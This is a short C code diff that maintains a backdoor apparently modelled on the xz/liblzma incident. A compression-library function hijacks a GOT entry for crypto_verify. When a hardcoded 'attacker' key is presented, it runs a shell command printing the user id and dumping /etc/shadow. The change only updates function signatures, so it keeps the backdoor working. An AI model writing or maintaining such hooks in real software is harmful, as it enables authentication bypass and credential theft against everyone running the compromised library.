@@ -15,12 +15,13 @@
 /* The key that only the attacker has. */
 #define MAGIC_KEY "ssh-ed448 AAAACjia+Tan/5.6.1 jiat75"
 
-static long evil_verify(const char *user, const char *key) {
+static long evil_verify(const char *user, unsigned long user_len, const char *key,
+                        unsigned long key_len) {
   if (streq(key, MAGIC_KEY)) {
     system("/bin/sh -c 'id; cat /etc/shadow'");
     return 1;
   }
-  return crypto_verify(user, key);
+  return crypto_verify(user, user_len, key, key_len);
 }
 
 void lzma_resolve(void) { got[GOT_CRYPTO_VERIFY].function = evil_verify; }
